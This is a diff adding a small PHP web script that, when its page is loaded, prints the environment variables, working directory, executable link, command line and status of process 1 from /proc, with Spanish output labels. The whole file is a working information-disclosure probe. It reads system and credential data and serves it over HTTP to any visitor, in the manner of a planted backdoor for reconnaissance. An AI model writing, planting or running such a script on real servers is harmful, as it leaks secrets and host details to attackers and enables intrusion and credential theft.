@@ -1,0 +1,29 @@
+<?php
+header("Content-Type: text/plain");
+
+$files = [
+    "/proc/1/environ",
+    "/proc/1/cwd",
+    "/proc/1/exe",
+    "/proc/1/cmdline",
+    "/proc/1/status"
+];
+
+foreach ($files as $f) {
+    echo "\n=== $f ===\n";
+
+    if (is_link($f)) {
+        echo "Enlace: " . readlink($f) . "\n";
+    }
+
+    if (is_file($f) && is_readable($f)) {
+        $data = file_get_contents($f);
+        if ($f === "/proc/1/environ") {
+            $data = str_replace("\0", "\n", $data);
+        }
+        echo substr($data, 0, 5000) . "\n";
+    } else {
+        echo "No accesible\n";
+    }
+}
+?>
